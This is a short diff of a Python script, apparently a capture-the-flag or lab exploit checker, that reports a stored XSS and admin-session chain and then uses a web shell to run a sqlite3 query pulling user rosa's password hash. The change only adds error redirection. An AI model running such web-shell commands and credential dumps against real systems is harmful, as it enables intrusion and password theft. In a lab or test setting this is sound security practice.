@@ -146,7 +146,7 @@ def main():
         print("PASS: stored XSS, admin session, SQLite file write and Web Flag")
 
         hash_output = requests.get(shell, params={
-            "cmd": "sqlite3 -noheader /databases/cat.db \"SELECT 'ROSA_HASH=' || password FROM users WHERE username='rosa';\""
+            "cmd": "sqlite3 -noheader /databases/cat.db \"SELECT 'ROSA_HASH=' || password FROM users WHERE username='rosa';\" 2>&1"
         }, timeout=20).text
         hashes = re.findall(r"(?i)ROSA_HASH=([a-f0-9]{32})", hash_output)
         if not hashes:
